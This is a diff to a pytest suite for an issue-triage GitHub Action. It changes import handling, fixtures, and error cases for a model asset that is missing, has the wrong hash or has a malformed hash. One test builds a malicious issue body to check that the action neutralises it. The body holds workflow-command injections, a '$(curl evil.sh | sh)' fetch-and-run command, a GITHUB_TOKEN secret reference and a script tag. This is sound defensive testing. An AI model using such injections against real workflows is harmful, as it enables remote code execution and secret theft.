@@ -14,7 +14,6 @@ from __future__ import annotations
 import hashlib
 import io
 import json
-import sys
 import tarfile
 import threading
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
@@ -22,8 +21,8 @@ from pathlib import Path
 
 import pytest
 
-sys.path.insert(0, str(Path(__file__).resolve().parents[1] / "action"))
-import triage  # noqa: E402
+import triage
+from tests.conftest import TEST_ASSET
 
 REPO = "acme/widgets"
 
@@ -103,10 +102,8 @@ def _repack(asset: Path, threshold: float) -> bytes:
 
 
 @pytest.fixture(scope="module")
-def assets(release_asset):
-    real = Path(release_asset["asset"]).read_bytes()
-    return {"real": real, "confident": _repack(Path(release_asset["asset"]), 0.0),
-            "uncertain": _repack(Path(release_asset["asset"]), 1.01)}
+def assets():
+    return {"real": TEST_ASSET.read_bytes(), "confident": _repack(TEST_ASSET, 0.0), "uncertain": _repack(TEST_ASSET, 1.01)}
 
 
 @pytest.fixture
@@ -209,7 +206,7 @@ def test_custom_label_names_from_repository_config(action, assets):
 
 def test_malicious_issue_body_is_inert(action, assets):
     nasty = ("::set-output name=x::y\n::add-mask::secret\n$(curl evil.sh | sh) `id` ${{ secrets.GITHUB_TOKEN }}\n"
-             "<!-- <script>alert(1)</script> -->\x00‮" + "<!--" * 5000)
+             "<!-- <script>alert(1)</script> -->\x00\u202e" + "<!--" * 5000)
     code, out, summary, api = action(nasty, nasty, assets["confident"], mode="strict")
     assert code == 0
     assert "::set-output" not in out and "::add-mask" not in out and nasty not in summary
@@ -219,7 +216,7 @@ def test_malicious_issue_body_is_inert(action, assets):
 @pytest.mark.parametrize("problem,kwargs,message", [
     ("missing asset (404)", {"status": 404}, "HTTP 404"),
     ("wrong hash", {"sha": "0" * 64}, "sha256 mismatch"),
-    ("not pinned", {"sha": "set-by-release"}, "no model is pinned"),
+    ("malformed hash", {"sha": "not-a-sha256"}, "64 hex characters"),
 ])
 def test_missing_or_corrupted_model_fails_clearly_without_writing(action, assets, problem, kwargs, message):
     code, out, summary, api = action(*SCENARIOS["clear bug"], assets["real"], mode="strict", **kwargs)
